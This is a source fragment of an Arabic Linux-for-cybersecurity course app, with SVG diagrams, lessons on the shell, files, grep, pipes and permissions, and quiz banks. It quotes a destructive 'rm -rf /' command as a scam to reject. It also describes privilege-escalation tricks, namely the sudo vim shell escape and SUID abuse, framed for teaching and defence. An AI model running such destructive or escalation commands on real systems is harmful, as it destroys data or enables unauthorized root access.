+${[['bin',20,'#4c8dff'],['etc',62,'#e94f64'],['home',104,'#7a5cff'],['root',146,'#e94f64'],['var',188,'#ff9f1c'],['tmp',230,'#55716d'],['usr',272,'#4c8dff'],['dev',314,'#55716d']].map(([n,x,c])=>`<path d="M180 32 L${x+18} 62" stroke="#9fb5b0" stroke-width="1.5" fill="none"/><rect x="${x}" y="62" width="36" height="24" rx="6" fill="${c}"/><text x="${x+18}" y="78" fill="#fff">${n}<\/text>`).join('')}
+<path d="M122 86 L100 120 M122 86 L144 120" stroke="#9fb5b0" stroke-width="1.5"/><rect x="74" y="120" width="52" height="22" rx="6" fill="#ece6ff"/><text x="100" y="135">ali<\/text><rect x="130" y="120" width="52" height="22" rx="6" fill="#ece6ff"/><text x="156" y="135">sara<\/text>
+<path d="M80 86 L60 160" stroke="#9fb5b0" stroke-width="1.5"/><rect x="20" y="160" width="80" height="22" rx="6" fill="#ffe4e8"/><text x="60" y="175">passwd<\/text>
+<path d="M206 86 L230 160" stroke="#9fb5b0" stroke-width="1.5"/><rect x="200" y="160" width="60" height="22" rx="6" fill="#fff1dc"/><text x="230" y="175">log<\/text>
+<path d="M100 142 L100 152" stroke="#9fb5b0"/><text x="100" y="196" fill="#55716d" font-size="10">/home/ali/notes.txt<\/text>
+<\/svg>`;
+const SVG_PERM=`<svg viewBox="0 0 360 150" font-family="JetBrains Mono,monospace" text-anchor="middle">
+<text x="180" y="34" font-size="26" font-weight="700"><tspan fill="#55716d">-<\/tspan><tspan fill="#17b890">rwx<\/tspan><tspan fill="#4c8dff">r-x<\/tspan><tspan fill="#e94f64">r--<\/tspan><\/text>
+<g font-size="11"><text x="98" y="58" fill="#55716d">النوع<\/text><text x="140" y="58" fill="#17b890">المالك u<\/text><text x="208" y="58" fill="#4c8dff">المجموعة g<\/text><text x="272" y="58" fill="#e94f64">الآخرون o<\/text><\/g>
+<g font-size="13"><rect x="20" y="74" width="100" height="30" rx="8" fill="#e6f7f1"/><text x="70" y="94">r = 4 قراءة<\/text><rect x="130" y="74" width="100" height="30" rx="8" fill="#e6f7f1"/><text x="180" y="94">w = 2 كتابة<\/text><rect x="240" y="74" width="100" height="30" rx="8" fill="#e6f7f1"/><text x="290" y="94">x = 1 تنفيذ<\/text><\/g>
+<text x="180" y="132" font-size="13" fill="#55716d">rwx=4+2+1=7 · r-x=4+1=5 · r--=4  ⇐  chmod 754<\/text>
+<\/svg>`;
+const SVG_PIPE=`<svg viewBox="0 0 360 110" font-family="JetBrains Mono,monospace" font-size="11" text-anchor="middle">
+<defs><marker id="pa" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M0 0L10 5L0 10z" fill="#55716d"/><\/marker><\/defs>
+<rect x="6" y="30" width="96" height="40" rx="10" fill="#4c8dff"/><text x="54" y="54" fill="#fff">cat auth.log<\/text>
+<rect x="132" y="30" width="96" height="40" rx="10" fill="#7a5cff"/><text x="180" y="54" fill="#fff">grep Failed<\/text>
+<rect x="258" y="30" width="96" height="40" rx="10" fill="#17b890"/><text x="306" y="54" fill="#fff">wc -l<\/text>
+<path d="M104 50 H128" stroke="#55716d" stroke-width="3" marker-end="url(#pa)"/><path d="M230 50 H254" stroke="#55716d" stroke-width="3" marker-end="url(#pa)"/>
+<text x="116" y="24" font-size="16" font-weight="700">|<\/text><text x="242" y="24" font-size="16" font-weight="700">|<\/text>
+<text x="54" y="92" fill="#55716d" font-size="10">كل الأسطر<\/text><text x="180" y="92" fill="#55716d" font-size="10">أسطر الفشل فقط<\/text><text x="306" y="92" fill="#55716d" font-size="10">عددها: 1543<\/text>
+<\/svg>`;
+const SVG_STREAMS=`<svg viewBox="0 0 360 140" font-size="11" text-anchor="middle" font-family="JetBrains Mono,monospace">
+<defs><marker id="sa" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M0 0L10 5L0 10z" fill="#55716d"/><\/marker><\/defs>
+<rect x="130" y="45" width="100" height="50" rx="12" fill="#17b890"/><text x="180" y="74" fill="#fff" font-size="13">الأمر<\/text>
+<rect x="6" y="50" width="86" height="40" rx="8" fill="#e6f0ff"/><text x="49" y="68">0 stdin<\/text><text x="49" y="82" font-size="9">لوحة المفاتيح<\/text>
+<path d="M94 70 H126" stroke="#55716d" stroke-width="2.5" marker-end="url(#sa)"/>
+<rect x="268" y="12" width="86" height="40" rx="8" fill="#e6f7f1"/><text x="311" y="30">1 stdout<\/text><text x="311" y="44" font-size="9">&gt; file<\/text>
+<rect x="268" y="88" width="86" height="40" rx="8" fill="#ffe4e8"/><text x="311" y="106">2 stderr<\/text><text x="311" y="120" font-size="9">2&gt;/dev/null<\/text>
+<path d="M232 60 L264 36" stroke="#55716d" stroke-width="2.5" marker-end="url(#sa)"/><path d="M232 80 L264 104" stroke="#55716d" stroke-width="2.5" marker-end="url(#sa)"/>
+<\/svg>`;
+const SVG_BOOT=`<svg viewBox="0 0 360 70" font-size="11" text-anchor="middle">
+${[['BIOS/UEFI','#55716d'],['GRUB','#7a5cff'],['Kernel','#e94f64'],['systemd','#4c8dff'],['تسجيل الدخول','#17b890']].map(([t,c],i)=>`<rect x="${6+i*71}" y="14" width="64" height="40" rx="9" fill="${c}"/><text x="${38+i*71}" y="38" fill="#fff">${t}<\/text>`).join('')}
+<\/svg>`;
+
+MODS.linux=[
+{id:'start',t:'البداية: ما هو لينكس وكيف تفكر الطرفية',sub:'تاريخ لينكس، النواة والتوزيعات، الطرفية والـ Shell، هيكل الملفات والتنقل.',vids:V('linux',[1,3],'لينكس الحلقة'),
+pages:[
+{h:'من أين جاء لينكس؟',b:`${figs(['tux','Tux: البطريق الرسمي لنظام لينكس'],['linus','لينوس تورفالدز، صاحب نواة لينكس'])}
+<p>في عام <b>1991<\/b> كتب الطالب الفنلندي <b>لينوس تورفالدز<\/b> نواة نظام تشغيل كهواية، ونشر الكود مجاناً على الإنترنت. في نفس الفترة كان مشروع <b>GNU<\/b> بقيادة ريتشارد ستالمان قد كتب أغلب أدوات النظام (المترجم، الطرفية bash، أوامر ls وcp...) لكن ينقصه نواة. اجتمع الاثنان فصار عندنا نظام كامل يسمى بدقة <b>GNU/Linux<\/b>.<\/p>
+<p>لينكس <b>مفتوح المصدر Open Source<\/b>: أي شخص يقرأ الكود ويعدّله وينشره. لهذا انتشر في كل مكان:<\/p>
+${cmp(['أين؟','مثال'],[['خوادم الإنترنت','أغلب مواقع العالم تعمل على خوادم لينكس'],['الهواتف','نظام Android مبني على نواة لينكس'],['الأجهزة الصغيرة','الراوتر، الكاميرات الذكية، Raspberry Pi'],['الحواسيب الخارقة','كل أقوى 500 حاسوب في العالم تعمل بلينكس'],['الأمن السيبراني','Kali وParrot وأغلب أدوات الاختراق والدفاع']])}`},
+{h:'النواة، الـ Shell، والتوزيعة',b:`<p>تخيّل لينكس كطبقات:<\/p>
+${pyr(['أنت (المستخدم)','التطبيقات: Firefox، Nmap، Wireshark','الـ Shell (bash/zsh): يترجم أوامرك','النواة Kernel: تدير المعالج والذاكرة والأقراص','العتاد Hardware'],['#17b890','#4c8dff','#7a5cff','#e94f64','#55716d'])}
+<p><b>النواة Kernel<\/b> هي قلب النظام وهي نفسها في كل التوزيعات. <b>التوزيعة Distribution<\/b> هي نواة + أدوات + واجهة + مدير حزم، مجمّعة بطريقة معينة.<\/p>
+${cmp(['العائلة','توزيعات','مدير الحزم'],[['Debian','Debian، Ubuntu، Kali، Parrot، Mint','apt / dpkg'],['Red Hat','RHEL، Fedora، CentOS Stream، Rocky','dnf / rpm'],['Arch','Arch، Manjaro','pacman']])}
+${figs(['kali','شعار Kali Linux: توزيعة اختبار الاختراق'],['ubuntu','شعار Ubuntu: الأشهر للمبتدئين والخوادم'])}
+${tip('لا تمسح ويندوز! ثبّت Kali أو Ubuntu داخل VirtualBox أو استخدم WSL في ويندوز. هكذا تجرّب بأمان.')}`},
+{h:'الطرفية: نافذتك على النظام',b:`${fig('cli','طرفية لينكس تعمل بـ bash')}
+<p><b>الطرفية Terminal<\/b> هي النافذة، و<b>الـ Shell<\/b> هو البرنامج الذي يقرأ ما تكتبه وينفذه. الأشهر <b>bash<\/b>، وفي Kali الحديثة <b>zsh<\/b>.<\/p>
+<p>اقرأ سطر الأمر (الـ Prompt) هكذا:<\/p>
+${sh([['whoami','kali'],['hostname','kali'],['pwd','/home/kali']])}
+<ul><li><code>kali@kali<\/code>: اسم المستخدم @ اسم الجهاز.<\/li><li><code>~<\/code>: اختصار لمجلدك الشخصي <code>/home/kali<\/code>.<\/li><li><code>$<\/code> مستخدم عادي، أما <code>#<\/code> فتعني أنك <b>root<\/b> (المدير الكامل)، فانتبه!<\/li><\/ul>
+<p>شكل أي أمر: <code>الأمر -خيارات وسائط<\/code>، مثل <code>ls -l /etc<\/code>: الأمر ls، الخيار -l (عرض طويل)، والوسيط /etc.<\/p>`},
+{h:'هيكل الملفات: كل شيء يبدأ من /',b:`${dg(SVG_FHS,'شجرة المجلدات في لينكس تبدأ من الجذر /')}
+<p>لا يوجد C: أو D: في لينكس. كل شيء شجرة واحدة جذرها <b>/<\/b>، وحتى الفلاشة تظهر كمجلد داخلها.<\/p>
+${cmp(['المجلد','ماذا فيه؟','لماذا يهم الأمن؟'],[['/etc','ملفات الإعدادات','passwd وshadow وإعدادات SSH، أول ما يقرأه المهاجم'],['/home','مجلدات المستخدمين','ملفات شخصية ومفاتيح SSH في .ssh'],['/root','مجلد المدير root','مقفول على غيره، والوصول له يعني السيطرة'],['/var/log','السجلات','أثر كل دخول وهجوم، يقرأها المدافع'],['/tmp','ملفات مؤقتة','يكتب فيه الجميع، فيستخدمه المهاجم لرفع أدواته'],['/bin و /usr/bin','البرامج والأوامر','ls وcat وpython'],['/dev','الأجهزة كملفات','/dev/sda القرص، /dev/null سلة المهملات'],['/proc','معلومات حية عن النظام والعمليات','/proc/cpuinfo مثلاً']])}`},
+{h:'التنقل: pwd و ls و cd',b:`${sh([['pwd','/home/kali'],['ls','Desktop  Documents  Downloads  notes.txt'],['ls -la','drwxr-xr-x  kali kali 4096 .\n-rw-r--r--  kali kali  220 .bashrc\n-rw-r--r--  kali kali   58 notes.txt'],['cd /etc',''],['cd ..',''],['cd ~','']])}
+${cmp(['الأمر','المعنى'],[['pwd','اطبع مكاني الحالي Print Working Directory'],['ls -l','قائمة طويلة: صلاحيات، مالك، حجم، تاريخ'],['ls -a','أظهر المخفية (التي تبدأ بنقطة مثل .bashrc)'],['cd مجلد','ادخل مجلداً'],['cd ..','ارجع مستوى للأعلى'],['cd ~ أو cd','ارجع لمجلدك الشخصي'],['cd -','ارجع للمجلد السابق']])}
+<p><b>المسار المطلق<\/b> يبدأ بـ / مثل <code>/var/log<\/code> ويعمل من أي مكان. <b>المسار النسبي<\/b> يبدأ من مكانك مثل <code>Documents/report.txt<\/code>.<\/p>
+${tip('زر Tab يكمل أسماء الملفات والأوامر تلقائياً، وسهم ↑ يعيد آخر أمر. استخدمهما دائماً لتوفير الوقت وتجنب الأخطاء.')}`},
+{h:'اطلب المساعدة من النظام نفسه',b:`<p>المحترف لا يحفظ كل شيء، بل يعرف كيف يسأل:<\/p>
+${cmp(['الطريقة','مثال'],[['man','man ls: الدليل الكامل للأمر (اخرج بـ q)'],['--help','ls --help: ملخص سريع للخيارات'],['whatis','whatis grep: وصف بسطر واحد'],['apropos','apropos copy: ابحث عن أوامر تخص النسخ'],['which','which python3: أين يوجد البرنامج؟'],['history','اعرض الأوامر التي كتبتها سابقاً']])}
+${warn('لا تنسخ أوامر من الإنترنت وتلصقها في الطرفية قبل أن تفهمها، خاصة التي تبدأ بـ sudo أو تحتوي rm -rf. هذا من أشهر أساليب خداع المبتدئين.')}
+${tip('تدرّب عملياً في قسم «التدريب» ← معمل الطرفية داخل التطبيق، ثم العب OverTheWire Bandit.')}`}],
+bank:[
+['ما الفرق بين الطرفية Terminal والـ Shell؟',['لا فرق','الطرفية نافذة، والـ Shell برنامج يفسر الأوامر وينفذها','الـ Shell هو النواة','الطرفية مدير حزم'],1,'الطرفية واجهة، وbash أو zsh هو المفسر.'],
+['ما الذي تشترك فيه كل توزيعات لينكس؟',['الواجهة الرسومية','مدير الحزم','النواة Kernel','الخلفية'],2,'النواة واحدة والتوزيعات تختلف في ما حولها.'],
+['أي مدير حزم تستخدمه Kali وUbuntu؟',['apt','dnf','pacman','brew'],0,'كلاهما من عائلة Debian.'],
+['في الـ Prompt ظهر الرمز # بدل $. ماذا يعني؟',['خطأ في النظام','أنت تعمل كـ root','الطرفية مغلقة','أنت في مجلد /tmp'],1,'# علامة المدير، فكن حذراً بكل أمر.'],
+['أين تُحفظ ملفات الإعدادات عادة؟',['/home','/etc','/tmp','/dev'],1,'مثل /etc/passwd و/etc/ssh/sshd_config.'],
+['أين تبحث عن سجلات النظام؟',['/var/log','/bin','/boot','/usr'],0,'السجلات في /var/log مثل auth.log.'],
+['المجلد الذي يستطيع كل المستخدمين الكتابة فيه ويستغله المهاجمون لرفع أدواتهم:',['/root','/etc','/tmp','/proc'],2,'/tmp قابل للكتابة للجميع.'],
+{t:'in',q:'اكتب الأمر الذي يطبع مسارك الحالي',a:['pwd'],ph:'الأمر',e:'pwd = Print Working Directory.'},
+{t:'in',q:'اكتب الأمر الذي يعرض كل الملفات بما فيها المخفية بصيغة طويلة',a:['ls -la','ls -al','ls -l -a','ls -a -l'],ph:'ls ...',e:'-l للصيغة الطويلة و-a للمخفية.'},
+{t:'tf',q:'الملف .bashrc ملف مخفي لأن اسمه يبدأ بنقطة.',a:true,e:'أي ملف يبدأ بنقطة يُخفى من ls العادي.'},
+{t:'tf',q:'المسار Documents/a.txt مسار مطلق.',a:false,e:'لا يبدأ بـ / فهو نسبي.'},
+['ماذا يفعل cd ..؟',['يحذف المجلد','يرجع مستوى للأعلى','يذهب للجذر','يعرض المخفي'],1,'.. تعني المجلد الأب.'],
+['أسرع طريقة لمعرفة خيارات أمر لا تعرفه:',['إعادة تثبيت النظام','man الأمر أو الأمر --help','حذف الأمر','sudo reboot'],1,'التوثيق المدمج أول مرجع.'],
+{t:'ord',q:'رتّب طبقات النظام من الأعلى (المستخدم) إلى الأسفل',o:['التطبيقات','الـ Shell','النواة Kernel','العتاد'],e:'أوامرك تمر عبر الـ Shell إلى النواة ثم العتاد.'},
+{sc:1,q:'صديقك أرسل لك أمراً «يسرّع النظام» يبدأ بـ sudo rm -rf / --no-preserve-root. ماذا تفعل؟',o:['أنفذه فوراً','أرفض؛ هذا يمسح النظام بالكامل','أنفذه بدون sudo','أنسخه لصديق آخر'],a:1,e:'rm -rf / يحذف كل شيء. لا تنفذ أمراً لا تفهمه.'},
+['أي عائلة تتبع لها Fedora؟',['Debian','Red Hat','Arch','Android'],1,'Fedora مدعومة من Red Hat وتستخدم dnf.']]},
+
+{id:'files',t:'الملفات والنصوص: إنشاء، بحث، أنابيب',sub:'إنشاء الملفات ونسخها ونقلها وحذفها، قراءة النصوص، البحث بـ find وgrep، الأنابيب وإعادة التوجيه.',vids:V('linux',[4,6],'لينكس الحلقة'),
+pages:[
+{h:'إنشاء ونسخ ونقل وحذف',b:`${sh([['mkdir -p lab/scans',''],['touch lab/targets.txt',''],['cp lab/targets.txt backup.txt',''],['mv backup.txt lab/old.txt',''],['rm lab/old.txt',''],['rm -r lab/scans','']])}
+${cmp(['الأمر','الوظيفة','خيار مهم'],[['mkdir','إنشاء مجلد','-p ينشئ المسار كاملاً'],['touch','إنشاء ملف فارغ أو تحديث تاريخه',''],['cp','نسخ','-r لنسخ مجلد كامل'],['mv','نقل أو إعادة تسمية','نفس الأمر للحالتين'],['rm','حذف ملف','-r للمجلدات، -f بلا سؤال'],['rmdir','حذف مجلد فارغ','']])}
+${warn('لا توجد سلة محذوفات في الطرفية! rm يحذف نهائياً. استخدم rm -i ليسألك قبل كل حذف حتى تعتاد.')}`},
+{h:'قراءة الملفات',b:`${cmp(['الأمر','متى تستخدمه؟'],[['cat','اعرض ملفاً قصيراً كاملاً'],['less','تصفّح ملفاً طويلاً (مسافة للتقدم، / للبحث، q للخروج)'],['head -n 20','أول 20 سطراً'],['tail -n 20','آخر 20 سطراً'],['tail -f','تابع الملف مباشرة وهو يُكتب؛ ممتاز لمراقبة السجلات'],['wc -l','عدّ الأسطر'],['file','ما نوع هذا الملف فعلاً؟ (لا تثق بالامتداد)']])}
+${sh([['file mystery.jpg','mystery.jpg: ELF 64-bit LSB executable'],['sudo tail -f /var/log/auth.log','Failed password for root from 45.13.x.x port 52214 ssh2']])}
+<p>لاحظ: ملف اسمه jpg لكنه في الحقيقة <b>برنامج تنفيذي<\/b>! هكذا يخفي المهاجمون البرمجيات الخبيثة، والأمر file يكشفها.<\/p>`},
+{h:'المحررات: nano و vim',b:`${fig('vim','شعار Vim: المحرر الأقوى والأصعب في البداية')}
+${cmp(['','nano','vim'],[['السهولة','سهل جداً، الاختصارات مكتوبة أسفل الشاشة','يحتاج تدريب'],['الحفظ','Ctrl+O ثم Enter','Esc ثم :w'],['الخروج','Ctrl+X','Esc ثم :q (أو :q! بلا حفظ)'],['متى؟','للتعديل السريع','موجود في كل خادم تقريباً، فتعلّم أساسياته']])}
+${tip('علقت في vim؟ اضغط Esc ثم اكتب :q! واضغط Enter. هذه أشهر نكتة بين مستخدمي لينكس.')}`},
+{h:'البحث عن الملفات: find و locate',b:`${sh([['find / -name "*.conf" 2>/dev/null | head -3','/etc/adduser.conf\n/etc/ca-certificates.conf\n/etc/debconf.conf'],['find /home -type f -size +50M',''],['find / -perm -4000 2>/dev/null','/usr/bin/passwd\n/usr/bin/sudo'],['find . -mtime -1','']])}
+${cmp(['الخيار','المعنى'],[['-name "x"','بالاسم (و-iname بلا حساسية للأحرف)'],['-type f / d','ملف / مجلد'],['-size +50M','أكبر من 50 ميغا'],['-mtime -1','عُدّل خلال آخر يوم، مفيد في التحقيق بعد اختراق'],['-perm -4000','ملفات SUID، يبحث عنها المخترق لرفع صلاحياته'],['-user ali','يملكها المستخدم ali']])}
+<p><code>locate<\/code> أسرع لأنه يبحث في قاعدة بيانات جاهزة (حدّثها بـ <code>sudo updatedb<\/code>) لكنه قد لا يرى الملفات الجديدة.<\/p>`},
+{h:'البحث داخل النصوص: grep',b:`<p>grep هو أكثر أمر ستستخدمه في التحليل الأمني: يبحث عن كلمة داخل الملفات.<\/p>
+${sh([['grep "Failed password" /var/log/auth.log | head -2','Failed password for root from 45.13.1.9\nFailed password for admin from 45.13.1.9'],['grep -ri "password" /var/www/ 2>/dev/null','/var/www/html/config.php:$db_password="S3cret!";'],['grep -v "^#" /etc/ssh/sshd_config','']])}
+${cmp(['الخيار','المعنى'],[['-i','تجاهل حالة الأحرف'],['-r','ابحث في كل الملفات داخل المجلد'],['-n','أظهر رقم السطر'],['-v','اعكس: الأسطر التي لا تحتوي الكلمة'],['-c','عدّ التطابقات فقط'],['-E','تعابير منتظمة موسعة، مثل "ssh|ftp"']])}
+<p>أدوات قريبة: <code>sort<\/code> ترتيب، <code>uniq -c<\/code> عدّ المكرر، <code>cut -d: -f1<\/code> قص عمود، <code>awk '{print $1}'<\/code> اطبع الحقل الأول.<\/p>`},
+{h:'الأنابيب وإعادة التوجيه',b:`${dg(SVG_PIPE,'الأنبوب | يمرر مخرجات أمر ليكون مدخلات الأمر التالي')}
+${dg(SVG_STREAMS,'كل أمر له ثلاث قنوات: مدخل، مخرج، وأخطاء')}
+${cmp(['الرمز','المعنى','مثال'],[['|','مرر المخرجات لأمر آخر','ls | wc -l'],['>','اكتب المخرجات في ملف (يمسح القديم)','nmap ... > scan.txt'],['>>','أضف لنهاية الملف','echo test >> log.txt'],['<','اقرأ المدخلات من ملف','sort < names.txt'],['2>','وجّه الأخطاء','2>/dev/null يرمي الأخطاء'],['&&','نفّذ التالي فقط إذا نجح الأول','apt update && apt upgrade']])}
+<p>مثال تحليل حقيقي: أكثر عناوين IP حاولت تخمين كلمة المرور:<\/p>
+<pre>grep "Failed password" auth.log | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head<\/pre>`}],
+bank:[
+['أي أمر ينشئ مسار مجلدات كاملاً دفعة واحدة؟',['mkdir -p a/b/c','touch a/b/c','cd -p a/b/c','mv -p a/b/c'],0,'-p تعني parents.'],
+['كيف تعيد تسمية ملف في لينكس؟',['rename فقط','mv old new','cp -r','rm'],1,'mv للنقل وإعادة التسمية.'],
+['لمتابعة سجل يُكتب الآن مباشرة:',['cat','head','tail -f','wc'],2,'-f تعني follow.'],
+['ملف اسمه photo.jpg، كيف تتأكد من نوعه الحقيقي؟',['ls','file photo.jpg','cd photo.jpg','touch photo.jpg'],1,'file يقرأ محتوى الملف لا اسمه.'],
+['ماذا يفعل 2>/dev/null؟',['يحذف الملف','يرمي رسائل الأخطاء بعيداً','يحفظ المخرجات','يشغل كـ root'],1,'القناة 2 هي الأخطاء و/dev/null ثقب أسود.'],
+['الفرق بين > و >>:',['لا فرق','> يستبدل المحتوى و>> يضيف للنهاية','>> يحذف الملف','> للأخطاء فقط'],1,'احذر: > يمسح القديم.'],
+['أي خيار في grep يعرض الأسطر التي لا تحتوي الكلمة؟',['-i','-v','-r','-c'],1,'-v = invert.'],
+['للبحث عن ملفات SUID في النظام:',['find / -perm -4000','grep -suid','ls -suid','locate suid'],0,'SUID لها البت 4000.'],
+{t:'in',q:'اكتب الأمر الذي يعدّ أسطر الملف data.txt',a:['wc -l data.txt','wc -l < data.txt','cat data.txt | wc -l'],ph:'wc ...',e:'wc -l يعدّ الأسطر.'},
+{t:'in',q:'ما الرمز الذي يمرر مخرجات أمر إلى أمر آخر؟',a:['|'],ph:'رمز واحد',e:'الأنبوب pipe.'},
+{t:'tf',q:'الأمر rm ينقل الملفات إلى سلة المحذوفات.',a:false,e:'rm يحذف نهائياً من الطرفية.'},
+{t:'tf',q:'locate قد لا يجد ملفاً أنشأته قبل دقيقة.',a:true,e:'لأنه يعتمد على قاعدة بيانات تُحدّث دورياً بـ updatedb.'},
+{t:'ord',q:'رتّب أوامر الأنبوب لعدّ محاولات الدخول الفاشلة',o:['cat auth.log','grep Failed','wc -l'],e:'اقرأ، صفِّ، عُدّ.'},
+['كيف تخرج من vim دون حفظ؟',['Ctrl+C','Esc ثم :q!','Ctrl+X','exit'],1,':q! تخرج بلا حفظ.'],
+{sc:1,q:'بعد اختراق خادم، تريد معرفة الملفات التي تغيرت آخر 24 ساعة في /var/www. أي أمر؟',o:['find /var/www -mtime -1','ls /var/www','rm -r /var/www','cat /var/www'],a:0,e:'-mtime -1 = عُدّل خلال آخر يوم.'},
+['أي أداة تقص عموداً من ملف مفصول بنقطتين مثل /etc/passwd؟',['cut -d: -f1','sort','head','touch'],0,'cut يقص الحقول بفاصل محدد.']]},
+
+{id:'perms',t:'المستخدمون والصلاحيات',sub:'المستخدمون والمجموعات، passwd وshadow، صلاحيات rwx والأرقام، chmod/chown، sudo، SUID والصلاحيات الخاصة.',vids:V('linux',[7,9],'لينكس الحلقة'),
+pages:[
+{h:'المستخدمون والمجموعات',b:`<p>لينكس نظام متعدد المستخدمين. لكل مستخدم رقم <b>UID<\/b>، ولكل مجموعة رقم <b>GID<\/b>.<\/p>
+${cmp(['النوع','UID','مثال'],[['root المدير','0','يستطيع كل شيء'],['حسابات النظام','1-999','www-data يشغّل خادم الويب، mysql'],['مستخدمون عاديون','1000+','kali، ali']])}
+${sh([['id','uid=1000(kali) gid=1000(kali) groups=1000(kali),27(sudo)'],['whoami','kali'],['groups','kali sudo'],['sudo useradd -m -s /bin/bash sara',''],['sudo passwd sara','New password:'],['sudo usermod -aG sudo sara','']])}
+${tip('كون المستخدم في مجموعة sudo يعني أنه يستطيع أن يصبح root. أول شيء يفعله المخترق بعد الدخول هو كتابة id وsudo -l.')}`},
+{h:'ملفا الحسابات: passwd و shadow',b:`<p>الملف <code>/etc/passwd<\/code> يقرأه الجميع ويحتوي قائمة الحسابات:<\/p>
+<pre>ali:x:1001:1001:Ali,,,:/home/ali:/bin/bash<\/pre>
+${cmp(['الحقل','المعنى'],[['ali','اسم المستخدم'],['x','كلمة المرور محفوظة في shadow'],['1001:1001','UID و GID'],['/home/ali','المجلد الشخصي'],['/bin/bash','الـ Shell؛ و/usr/sbin/nologin يعني حساب لا يدخل']])}
+<p>أما <code>/etc/shadow<\/code> فلا يقرأه إلا root، وفيه <b>هاش<\/b> كلمات المرور:<\/p>
+<pre>ali:$6$Gx9..salt..$kQ2...hash...:19700:0:99999:7:::<\/pre>
+<p><code>$6$<\/code> تعني SHA-512 مع <b>Salt<\/b>، و<code>$y$<\/code> تعني yescrypt (في التوزيعات الحديثة).<\/p>
+${warn('إذا كان /etc/shadow قابلاً للقراءة لغير root فهذه ثغرة خطيرة: المهاجم ينسخ الهاش ويكسره بأداة John the Ripper أو Hashcat.')}`},
+{h:'قراءة الصلاحيات rwx',b:`${dg(SVG_PERM,'كيف تقرأ سلسلة الصلاحيات وتحوّلها لأرقام')}
+${sh([['ls -l script.sh','-rwxr-xr-- 1 ali devs 512 Dec 7 script.sh']])}
+${cmp(['','ملف','مجلد'],[['r قراءة','قراءة المحتوى','عرض قائمة الملفات بـ ls'],['w كتابة','تعديل المحتوى','إنشاء وحذف ملفات داخله'],['x تنفيذ','تشغيله كبرنامج','الدخول إليه بـ cd']])}
+<p>الحرف الأول: <code>-<\/code> ملف، <code>d<\/code> مجلد، <code>l<\/code> رابط.<\/p>`},
+{h:'chmod و chown: تغيير الصلاحيات والملكية',b:`${cmp(['الرقم','الصلاحية','الاستخدام الشائع'],[['777','rwxrwxrwx','خطير! الكل يعدّل'],['755','rwxr-xr-x','سكربتات وبرامج'],['644','rw-r--r--','ملفات عادية'],['600','rw-------','مفاتيح SSH الخاصة وملفات سرية'],['700','rwx------','مجلد .ssh']])}
+${sh([['chmod 600 id_rsa',''],['chmod +x scan.sh',''],['chmod u+x,g-w,o-r file',''],['sudo chown ali:devs report.txt',''],['umask','0022']])}
+<p>الطريقة الرمزية: <code>u<\/code> المالك، <code>g<\/code> المجموعة، <code>o<\/code> الآخرون، <code>a<\/code> الكل، مع <code>+ - =<\/code>.<\/p>
+<p><b>umask<\/b> تحدد الصلاحيات الافتراضية للملفات الجديدة: 666−022 = 644.<\/p>
+${warn('chmod 777 «لحل المشكلة» عادة سيئة تفتح ثغرة: أي مستخدم أو أي عملية مخترقة تستطيع تعديل الملف.')}`},
+{h:'root و sudo و su',b:`<p><b>root<\/b> يتجاوز كل الصلاحيات. لهذا لا نعمل كـ root دائماً، بل نستخدم <b>sudo<\/b> لأمر واحد:<\/p>
+${sh([['sudo apt update','[sudo] password for kali:'],['sudo -l','User kali may run the following commands:\n    (ALL : ALL) ALL\n    (root) NOPASSWD: /usr/bin/vim'],['su - sara','Password:']])}
+<p>الإعدادات في <code>/etc/sudoers<\/code> (عدّلها فقط بـ <code>visudo<\/code>). وكل استخدام لـ sudo يُسجّل في <code>/var/log/auth.log<\/code>.<\/p>
+${note('في المثال أعلاه kali يستطيع تشغيل vim كـ root بلا كلمة مرور. المخترق يفتح vim ثم يكتب :!/bin/bash فيحصل على طرفية root! موقع GTFOBins يجمع هذه الحيل، والمدافع يستخدمه ليعرف ما يجب ألا يسمح به.')}`},
+{h:'الصلاحيات الخاصة: SUID و SGID و Sticky',b:`${cmp(['الصلاحية','الرقم','العلامة','المعنى'],[['SUID','4000','rws في المالك','البرنامج يعمل بصلاحية مالكه (غالباً root) مهما كان المشغّل'],['SGID','2000','rws في المجموعة','يعمل بصلاحية المجموعة، وفي المجلد ترث الملفات مجموعته'],['Sticky','1000','t في الآخرين','في مجلد مشترك، كل شخص يحذف ملفاته فقط (مثل /tmp)']])}
+${sh([['ls -l /usr/bin/passwd','-rwsr-xr-x 1 root root 68208 /usr/bin/passwd'],['ls -ld /tmp','drwxrwxrwt 18 root root 4096 /tmp']])}
+<p>passwd يحتاج SUID لأنه يكتب في shadow نيابة عنك. لكن لو وُضع SUID على برنامج مثل <code>find<\/code> أو <code>python<\/code> فهذا طريق مباشر لرفع الصلاحيات <b>Privilege Escalation<\/b>.<\/p>
+${tip('تمرين: نفذ find / -perm -4000 2>/dev/null على جهازك، ثم ابحث عن كل نتيجة في GTFOBins.')}`}],
+bank:[
+['ما UID المستخدم root؟',['0','1','1000','65535'],0,'root دائماً 0.'],
+['أي ملف يحتوي هاش كلمات المرور؟',['/etc/passwd','/etc/shadow','/etc/hosts','/etc/group'],1,'shadow لا يقرأه إلا root.'],
+['ماذا يعني x في الحقل الثاني من /etc/passwd؟',['الحساب معطل','كلمة المرور في /etc/shadow','الحساب بلا كلمة مرور','المستخدم root'],1,'الهاش نُقل إلى shadow للأمان.'],
+['chmod 600 id_rsa تعني:',['الكل يقرأ','المالك قراءة وكتابة فقط','المالك تنفيذ فقط','حذف الملف'],1,'6=rw للمالك و0 للبقية.'],
+['ما الرقم المقابل لـ rwxr-x---؟',['750','755','640','700'],0,'7،5،0.'],
+['صلاحية x على مجلد تعني:',['حذفه','الدخول إليه بـ cd','تشغيله كبرنامج','نسخه'],1,'في المجلد x تعني العبور.'],
+['أي أمر يغير مالك الملف؟',['chmod','chown','chgrp فقط','sudo'],1,'chown user:group file.'],
+['لماذا يحمل /usr/bin/passwd صلاحية SUID؟',['للتجميل','ليكتب في /etc/shadow بصلاحية root عند تغيير كلمة مرورك','ليحذف المستخدمين','ليعمل بسرعة'],1,'SUID يشغله بصلاحية مالكه root.'],
+{t:'in',q:'اكتب الصلاحية الرقمية لـ rw-r--r--',a:['644'],ph:'ثلاثة أرقام',e:'6،4،4.'},
+{t:'in',q:'اكتب الأمر الذي يعرض ما يُسمح لك تشغيله بـ sudo',a:['sudo -l'],ph:'sudo ...',e:'sudo -l أول أمر في رفع الصلاحيات.'},
